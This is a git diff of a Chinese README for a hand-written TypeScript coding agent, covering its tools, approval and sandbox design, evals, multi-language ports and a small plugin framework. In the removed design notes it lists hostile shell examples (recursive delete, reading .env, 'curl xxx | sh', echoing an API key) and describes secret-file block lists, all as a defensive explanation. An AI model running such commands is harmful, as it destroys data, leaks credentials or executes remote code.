@@ -1,251 +1,317 @@
-# 一个手写的极简 Coding Agent
+# 从零手写一个 Coding Agent
 
-> 约 890 行 TypeScript，从零实现的最小 coding agent。
-> **零运行时依赖，无构建步骤** —— Node 24 原生执行 `.ts`。
+> **一个能用的 agent · 一把量它的尺子 · 它的多语言复现 · 一个从零写的插件框架**
+>
+> 全部零运行时依赖，无构建步骤 —— Node 24 直接跑 `.ts`。
 
-这个项目的目标不是"又一个调 SDK 的 demo"，而是把 agent 的每一层拆开、自己写一遍：
-上下文怎么组织、工具怎么派发、流式怎么解析、沙箱怎么划边界、危险操作怎么审批。
+这个仓库不是"又一个调 SDK 的 demo"。
+
+它是把 agent 的每一层拆开、自己写一遍的过程：
+上下文怎么组织、工具怎么派发、流式怎么解析、沙箱怎么划边界、危险操作怎么审批、
+插件怎么装配、失败怎么回滚。
+
+**四块内容，四种不同的目的。**
 
 ---
 
-## 它长什么样
+## 仓库里有什么
+
+| 目录 | 是什么 | 规模 | 状态 |
+|---|---|---|---|
+| **`app/`** | 手写的 coding agent（主线） | 1067 行 / 6 工具 | ✅ 可用 |
+| **`evals/`** | 它的标尺：10 个固定任务 + 基线 | 263 行 | ✅ 有基线 |
+| **`polyglot/`** | 同一个内核，五种语言各写一遍 | 5 个实现 | ✅ |
+| **`miniplugin/`** | 从零写的插件容器（6 步） | 138 行 | ✅ 能装能拆 |
+| `tools/` | 一个环境补丁脚本（见文末） | 1 个脚本 | ✅ |
+| `docs/` `reference/` | 学习资料与早期脚手架（不入库） | — | — |
+
+---
+
+# 一、`app/` —— 能用的那个
+
+```powershell
+cd app
+node main.ts              # 交互式
+node main.ts --resume     # 恢复上次会话
+```
+
+需要 `app/.env`：
 
 ```
-你 > 在 hello.ts 里把 add 改成 subtract
+OPENAI_API_KEY=sk-...
+OPENAI_BASE_URL=https://api.deepseek.com
+AGENT_MODEL=deepseek-flash
+```
 
-⚙ read_file {"path": "hello.ts"}
-  → import { greet } from './greet.ts'
-💭 思考中…
-⚙ str_replace {"path": "hello.ts", "old_string": "return a + b;", "new_string": "return a - b;"}
+## 它跑起来是什么样
 
-  ⚠️  即将执行 str_replace {"path":"D:\\...\\app\\hello.ts","old_string":"return a + b;","new_string":"return a - b;"}
+```
+你 > 哪里调用了 runTool？
+
+⚙ search {"pattern": "runTool", "path": "."}
+  │ agent.ts: 2 处
+  │   3: import { tools, runTool, type Approver } from './tools.ts'
+  │   46: content = await runTool(call.function.name, args, approve)
+  │ tools.ts: 1 处
+  │ 370: export async function runTool(
+```
+
+```
+你 > 跑一下 tsc
+
+⚙ run_shell {"command": "npm run typecheck"}
+  ⚠️  即将执行 run_shell {"command":"npm run typecheck"}
   允许吗？(y/N) y
-  → 已修改 hello.ts：替换 1 处。文件从 8 行变成 8 行。
-
-已改完。现在 `subtract(1, 2)` 会输出 `-1`。
+  │ 退出码: 0
 ```
 
-那一轮里发生的事：模型自己决定读哪个文件、用什么锚点、改什么内容；
-你只需要在真正写盘前点一下 `y`。
-
----
-
-## 能力
-
-**五个工具**
+## 六个工具
 
 | 工具 | 审批 | 说明 |
 |---|:---:|---|
 | `read_file` | — | 读文件 |
-| `list_dir` | — | 列目录（文件/目录分组） |
+| `list_dir` | — | 列目录 |
+| `search` | — | 按内容搜索（文件分组、匹配数降序、跳过敏感与二进制文件） |
 | `write_file` | ✅ | 整体覆盖写入 |
 | `str_replace` | ✅ | 精确局部替换，**要求匹配唯一** |
-| `run_shell` | ✅ | 跑命令（`tsc` / 测试 / 构建），返回退出码 + stdout + stderr |
-
-**harness 层**
-
-- **流式输出**：文本逐字显示；`tool_calls` 按 `index` 归并（参数是分片来的）
-- **思考提示**：模型真正推理时才显示 `💭`（不是每轮无脑闪一下）
-- **沙箱**：所有路径 `resolve` 后校验必须在工作目录内
-- **敏感文件黑名单**：`.env` / `*.pem` / `*.key` / `id_rsa` 等，前缀 + 固定名 + 后缀三档匹配
-- **审批**：写操作前暂停，显示**解析后的真实绝对路径**（不是模型声称的路径）
-- **会话持久化**：append-only 事件日志落 JSONL，`--resume` 恢复
-- **token 计量**：每轮显示 `⤷ 上下文 N tokens · 输出 M（其中思考 K）`
-- **命令执行**：超时可配、输出首尾保留中段截断、子进程环境变量剔除密钥
-- **重试**：文件被占用（`EBUSY`/`EPERM`）时线性退避重试
-- **步数上限**：防死循环烧钱
-
----
+| `run_shell` | ✅ | 跑命令，超时 + 输出截断 + 子进程环境变量过滤 |
 
 ## 架构
 
 ```
 app/
-├─ main.ts       128 行   REPL · 装配 · 渲染 · --resume
+├─ main.ts       130 行   REPL · 装配 · 渲染 · --resume
 ├─ agent.ts       56 行   while 循环 · 工具编排 · 步数上限
 ├─ provider.ts   155 行   HTTP · SSE 解析 · tool_calls 累积 · usage
-├─ tools.ts      415 行   5 个工具 · 沙箱 · 审批 · 派发
+├─ tools.ts      592 行   6 个工具 · 沙箱 · 审批 · 单一派发入口
 ├─ session.ts     95 行   事件日志 · 投影 · JSONL 落盘
 └─ types.ts       39 行   纯类型
-
-                888 行   合计
 ```
 
-**依赖方向单一向下，无环：**
+**依赖方向单一向下：** `main → agent → provider/tools/session → types`。
 
-```
-main.ts ──→ agent.ts ──→ provider.ts
-   │            ├──────→ tools.ts
-   │            └──────→ session.ts
-   └───────────────────→ (装配以上全部)
-
-types.ts  ← 被所有层引用，不依赖任何东西
-```
-
-判断分层是否做对了，有个简单的检验：**`main.ts` 里出现 `fetch`、`readFile`、`JSON.parse` 吗？**
-应该一个都没有 —— 它只负责接线。
+判断分层是否做对了，有个简单的检验：**`main.ts` 里出现 `fetch`、`readFile`、`JSON.parse` 吗？** 应该一个都没有。
 
 ---
 
-## 快速开始
+# 二、`evals/` —— 它的标尺
+
+没有它的时候，改完一句 prompt 只能"感觉好像好了一点"。
+
+有了它，是 `步数 9 → 4 → 2`、`tokens 3092 → 2216`。
+
+`evals/tasks.md` 里是 10 个固定任务，每个都有**二进制判定标准**（不是"答得好不好"，是"读文件里有没有 `hello`"、"日志里有没有触及 `.env`"）。
+
+`evals/RESULTS.md` 里是基线记录和变更日志。
+
+**这个目录存在的理由**：`evals/` 让改动从"感觉"变成"数字"。一句 prompt 把上下文从 5125 降到 1178 ——
+**那个结论只有在有基线的情况下才成立。**
+
+---
+
+# 三、`polyglot/` —— 同一个内核，五种语言
+
+同一个任务（读 `.env` → 流式请求 → 解析 SSE → 逐字打印），用五种语言各写一遍。
+
+| 语言 | 行数 | 依赖 |
+|---|---:|---|
+| Python | 108 | **0**（`urllib` + `json` 都是标准库） |
+| Rust | 127 | reqwest + serde_json |
+| C# | 155 | **0**（`HttpClient` + `System.Text.Json` 在 BCL 里） |
+| C++ | 187 | libcurl + nlohmann/json |
+| **C** | **312** | libcurl + cJSON |
+
+## 它证明了什么
+
+> **标准库里同时带 HTTP 客户端和 JSON 解析的，只有 Python / C# / Node 三个。**
+> **而这三个恰好都能"零依赖写一个 agent"。**
+
+C 版本 312 行，**其中真正的业务逻辑只有约 60 行** —— 剩下是动态字符串、内存管理、错误处理样板。
+
+**C/C++/Rust 的困难，主要不是语言，是"依赖从哪来"本身就是一个工程决定。**
+
+详见 [`polyglot/README.md`](polyglot/README.md)。
+
+---
+
+# 四、`miniplugin/` —— 从零写的插件框架
+
+用 138 行实现 DSH / Cordis 的核心机制：**空壳 + 声明 + 依赖求解 + fail-loud + 回滚**。
 
 ```powershell
-cd app
-npm install                 # 只为类型提示，运行时不需要
-
-# 配置
-Copy-Item .env.example .env      # 或手动创建，见下
+cd miniplugin
+node main.ts              # 装配并运行
 ```
 
-`.env`（任选一家 OpenAI 兼容厂商，改 `OPENAI_BASE_URL` 即可切换）：
+## 它证明的核心事实
+
+`profiles/repl.json` 是**故意倒序写的**（`tools` 依赖 `sandbox`，但 `sandbox` 排在后面）：
 
 ```
-OPENAI_API_KEY=sk-...
-OPENAI_BASE_URL=https://api.deepseek.com/v1
-AGENT_MODEL=deepseek-chat
+装配过程：
+  ✓ llm
+  ✓ sandbox
+  ✓ session
+  ✓ tools   ← sandbox
+  ✓ agent   ← llm, session, tools
+  ✓ repl    ← agent, session
 ```
+
+**行序完全乱了，装配顺序完全正确。**
+
+这就是 Cordis 文档里那句注释的实现：
+
+> *"Row order carries no load semantics (activation is service-availability driven)"*
+
+## 六步走到这里
+
+| 步骤 | 内容 |
+|---|---|
+| 1 | 服务表 + `provide`/`get`/`has` |
+| 2 | `PluginEntry` + `inject`，依赖缺失在装配层报错 |
+| 3 | 多轮扫描，顺序由依赖决定 |
+| 4 | 装配文件驱动（JSON + 动态 import + config 透传） |
+| 5 | fail-loud：一次报全失败插件、缺失服务、config 形状 |
+| 6 | dispose + 逆序回滚 |
+
+**步骤 7（`provides` + 环检测）和 8（把 `app/` 转成插件）留在
+[`MINIPLUGIN-PLAN.md`](MINIPLUGIN-PLAN.md) 里当路线图，没有做。**
+
+---
+
+# 这些代码背后的六个判断
+
+**不是"我做了什么"，是"我认为什么是对的"** —— 每一条都对应一次真实的翻车。
+
+## ① 未被执行的代码不可信
+
+`assertNotSecret()` 写好了、逻辑正确、code review 能过 —— **但从来没有被调用**。
+
+结果：`.env` 被读了出来，API key 出现在终端回滚缓冲里。
+
+> **每加一个函数，必须能指出"哪一行会走到它"。** 说不出来，它就还不存在。
+
+## ② 静默失败是最贵的失败
+
+这个项目里出现过四次"失败和没问题长得一模一样"：
+
+| 现象 | 你以为 | 实际 |
+|---|---|---|
+| 含引号的命令返回空 | 没匹配到 | `execFile` 用 `\"` 转义，`cmd.exe` 不认 |
+| `path` 指向一个文件 | 没找到 | `readdir` 抛 `ENOTDIR` 被吞掉 |
+| 二进制文件被跳过 | 不存在 | 静默跳过，不报告 |
+| 错误信息打印 `{name}` | 输出正常 | 少了 `$`，字符串没插值 |
+
+**修复方式统一是：让失败说人话。** 路径不存在就抛错，跳过文件就在结果里附一句。
+
+## ③ 类型能守的交给编译器，但类型看不见"没调用"
+
+`ToolDefinition` 一加上，`funtion` / `prameters` 两个拼写错误立刻变成编译错误。
+
+**但**：
+
+```ts
+plugins[i].plugin(ctx)      // ← 不小心删掉这一行
+```
+
+**tsc 一声不吭。** 因为"没调用"在类型上和"故意不调用"完全一样。
+
+> **编译通过只是第一关，不是终点。**
+
+## ④ 类型对了 ≠ 语义对了
+
+`a[0] = b[0]` 和 `a[0] - b[0]` —— 两个都是 `number`，前者既排不了序、还会就地污染数据。
+
+**这个项目里一共六次"语法合法、类型合法、语义不是你想的那个"**：
+
+`a[0] = b[0]` / `{name}` / `` `${array}` `` / `Object.keys(config)` / `await fn`（少一对括号） / `?.` vs `??`
+
+## ⑤ 装不起来就该死，别半残启动
+
+装配失败时的两种选择：
+
+| 做法 | 结果 |
+|---|---|
+| 静默返回装了一半的容器 | 在某个无关的地方崩，错误归属不清 |
+| **抛错 + `process.exitCode = 1`** | 立刻知道"是接线错了" |
+
+**这也是 DSH 的 `dsh-app-boot` 里那句 "fail-loud Loader guards" 的意思。**
+
+## ⑥ 失败时不要留下垃圾
+
+装配到第 4 个插件时崩了 —— 前 3 个已经启动，它们开的定时器、端口、子进程没人管。
+
+**所以要 dispose，而且要逆序。**
+
+```
+启动：  provider → leaky → consumer
+拆卸：  consumer → leaky → provider      ← 先拆依赖者
+```
+
+**正序拆会让"依赖者"拿到一个已经拆掉的"被依赖者" —— 经典的 use-after-free。**
+
+实测效果（`plugins/leaky.ts` 起了一个 60 秒定时器）：
+
+```
+  [leaky] 定时器已清理
+残留资源:  [ 'CloseReq', 'PipeWrap' ]    ← 没有 Timeout
+```
+
+**没有这行清理，进程不会退出** —— 泄漏不是抽象的，是"命令跑完不回提示符"。
+
+---
+
+# 已知限制
+
+| 限制 | 说明 |
+|---|---|
+| 只实现 OpenAI 兼容协议 | 没有 Anthropic Messages / Responses API |
+| 上下文不压缩 | 工具读进来的大文件会一直留在历史里 |
+| 单会话 | 固定 `default`，没有多会话管理 |
+| `run_shell` 无沙箱化 | 它的唯一防线是审批（唯一一处"安全性不由代码保证"的地方） |
+| `run_shell` 的 Windows 编码 | 针对中文 Windows 做了 GBK 兜底，非中文 locale 需调整 |
+| `miniplugin` 未做环检测 | 循环依赖只报"缺少"，报不出环路 |
+| 没有测试 | `evals/` 是人工跑的人工判，不是自动化 |
+
+---
+
+# 一个环境备注（只在特定机器上会遇到）
+
+这台机器上装了透明加密软件。它会让**同一个文件对不同的进程呈现出不同的字节** ——
+写文件的那个进程（agent / node）看到明文，另一部分进程（python、MSBuild、有时是 git）
+看到被包了一层的密文。
+
+**所以有两个症状，需要两个脚本：**
+
+| 症状 | 脚本 | 它修的是什么 |
+|---|---|---|
+| 编辑器 / python / MSBuild 打开文件是乱码 | `tools/fix-encoding.ps1` | **工作区**里的文件 |
+| `git clone` 下来是乱码、或 `git show` 里显示 `Bin` | `tools/check-blobs.ps1` | **git 对象库**里存了什么 |
+
+## 为什么需要两个
+
+`fix-encoding.ps1` 只修工作区。但 git 可能在修之前（或之后）读到过密文，
+于是**把密文存进了对象库** —— 那时你本地一切正常，**但别人 clone 下来是垃圾**。
+
+## 提交流程（在这台机器上）
 
 ```powershell
-node main.ts              # 新会话
-node main.ts --resume     # 恢复上次会话
-npm run typecheck         # 类型检查（tsc --noEmit）
+# 1. 修工作区
+powershell -ExecutionPolicy Bypass -File tools\fix-encoding.ps1
 
-# 退出
-你 > break
+# 2. add + commit
+
+# 3. 验证 git 存的是文本，不是密文
+powershell -ExecutionPolicy Bypass -File tools\check-blobs.ps1
+#    → BINARY: 0  才合格；否则按提示重转码 + amend
 ```
 
-> **不需要 tsx、不需要编译。** Node 22.6+ 原生支持 TypeScript 类型擦除。
+**注意 `check-blobs.ps1` 用的是「空树 → HEAD」的对比，不是 `git diff --cached`。**
+后者在"HEAD 那一侧已经是二进制"时会给整行打 `-  -`，**分不清是哪一侧的问题**。
 
----
+## 根治
 
-## 六个值得说的设计决定
-
-### 1. 日志是唯一真相，请求是投影
-
-上下文**不是**一个 `messages` 数组，而是 append-only 的事件日志 + 一个纯函数投影：
-
-```ts
-session.append({ type: 'user', content: '帮我读 package.json' })
-session.messages()   // → 现算出该发给模型的 ChatMessage[]
-```
-
-好处：会话可恢复、可回放、可调试；压缩旧历史只需要在投影时跳过事件，**不用改历史本身**。
-坏处：每次请求都要重算一遍（对这个规模完全无所谓）。
-
-### 2. 流式只改「怎么拿到 message」，不改「message 长什么样」
-
-`chatStream()` 返回的类型和同步调用完全一样。所以把非流式切到流式，**`agent.ts` 只改了一行**，下游的工具派发、审批、事件推送全都不用动。
-
-### 3. 沙箱是「通道」，不是「每个工具的义务」
-
-早期每个工具的 `run` 里都要自己写 `resolveInCwd()` + `assertNotSecret()`。现在工具只声明：
-
-```ts
-pathArg: string | null        // 必填，强迫你显式决定碰不碰文件
-requiresApproval: boolean     // 同上
-```
-
-守卫统一在 `runTool()` 这个唯一入口执行。**忘记检查在类型层面就写不出来** —— 不是靠"记得"。
-
-### 4. 危险操作前会停一下，而且显示的是**真实目标**
-
-审批提示里的路径是 `resolveInCwd()` **之后**的绝对路径。模型可以说 `path: "a.txt"`，
-但它改不了 `resolve` 的结果 —— 想写 `C:\Windows\...` 的话，你在提示里会看到那个完整路径。
-
-### 5. 用类型守住不变式
-
-调用模型的那段代码长这样：
-
-```ts
-let content: string
-try {
-    const args = JSON.parse(call.function.arguments)    // 也放在 try 里
-    content = await runTool(call.function.name, args, approve)
-} catch (err) {
-    content = `Error: ${...}`
-}
-
-session.append({ type: 'tool', tool_call_id: call.id, content })   // 无条件 append
-```
-
-`content` 是 `string`（不是 `string | undefined`），所以**每条路径都必须赋值**。
-一旦漏了，编译不过。于是"每个 tool_call 都有配对结果"这条协议要求就**不可能被忘记**——
-而它是 OpenAI / Anthropic 都会在下一轮用 400 拒绝你的硬约束。
-
-> `JSON.parse` 曾经在 `try` **外面** —— 模型吐出半截 JSON 时会抛到最外层，
-> 触发整轮回滚，连已经成功的工具结果一起丢掉。挪进 `try` 之后它只是一条错误消息。
-
-### 6. 有一个工具无法沙箱化 —— 所以它的安全模型是"人"
-
-`read_file` / `write_file` / `str_replace` 都受 `resolveInCwd` + `assertNotSecret` 保护，
-那是**代码层面的真防护**。
-
-`run_shell` 没有。任意命令的行为无法静态判定 ——
-`cd .. && del /s /q *`、`type ..\..\.env`、`curl xxx | sh`，没有一条规则能覆盖。
-
-所以这个工具的唯一防线是 **`requiresApproval` + 让人看懂命令**：
-
-- `pathArg: null` —— 没有路径可以给沙箱校验
-- 审批提示用 `JSON.stringify(args)` 原样展示 —— JSON 转义精确到字节，不会被同形字或空白骗过去
-- 子进程的环境变量剔除 `KEY` / `TOKEN` / `SECRET` / `PASSWORD` —— 防止 `echo %OPENAI_API_KEY%` 绕过文件黑名单
-- 超时和输出截断只是**止损**，不是防护
-
-**这是整个项目里唯一一处「安全性不由代码保证」的地方。**
-诚实地写出来，比假装它和别的工具一样安全要好。
-
----
-
-## 已知限制
-
-- 只实现 OpenAI 兼容协议（`/chat/completions`），没有 Anthropic Messages / Responses API
-- `str_replace` 没有 diff 预览（审批时看到的是原始参数）
-- 上下文不压缩：工具读进来的大文件会一直留在历史里
-- 单会话（固定 `default`），没有多会话管理
-- **`run_shell` 在 Windows 上对 GBK 输出做了针对性解码**（`TextDecoder('gbk')` 兜底）。
-  这是中文 Windows 的补丁，不是通用方案 —— Node 没有读 OEM 代码页的接口，换 locale 可能需要调整
-- `run_shell` 的 `timeout` 在 Windows 上只杀 `cmd.exe`，不保证杀掉它的子进程
-- 没有 `edit` 之外的结构化编辑（重命名、批量替换等）
-
----
-
-## 这个项目教给我的四件事
-
-写的过程中踩的坑，比功能本身更有价值：
-
-**① 边界无处不在**
-
-同一个主题出现了五次：SSE 事件被 TCP 切断、UTF-8 汉字被切在字节中间、
-`tool_calls` 参数被切成碎片、CRLF vs LF、以及文件句柄被安全软件抢走。
-
-**结论：永远不要把「格式」和「时序」当成理所当然。**
-
-**② 「写好了」和「接上了」是两件事**
-
-这个项目里出现过五次"代码写了但没有一条真实路径会执行它"：
-安全检查函数忘了调用、守卫入口没接上、回调参数没用、整个流式函数成了死代码。
-
-其中最危险的一次：`assertNotSecret()` 写好了、正确、review 能过，但**从来没被调用** ——
-于是 `.env` 被读了出来，API key 出现在终端回滚缓冲里。
-
-**结论：未被执行的代码不可信。每加一个函数，必须有一条能走到它的真实调用。**
-
-**③ 类型能表达的，就让编译器去守**
-
-字段名写错（`role: 'usr'`、`prameters`、`funtion`）编译器不管 —— 直到你给它一个类型。
-`ToolDefinition` 一加上，两个拼写错误立刻变成编译错误。
-
-**但也有类型表达不了的东西**：`required` 里的字段是否真在 `properties` 里声明，
-这种约束只能靠运行时自检或测试。
-
-**④ 类型对了 ≠ 语义对了**
-
-```ts
-.sort((a, b) => a[0] = b[0])    // 赋值，不是减法
-```
-
-两个都是 `number`，tsc 一声不吭，而前者既排不了序、还会就地污染数据。
-
-**结论：编译通过只是第一关。运行验证、grep 检查、看日志 —— 每一层都在抓不同类型的问题。**
+**把仓库放到不被加密软件监控的目录。** 上面两个脚本都只是补丁。
 
 ---
 
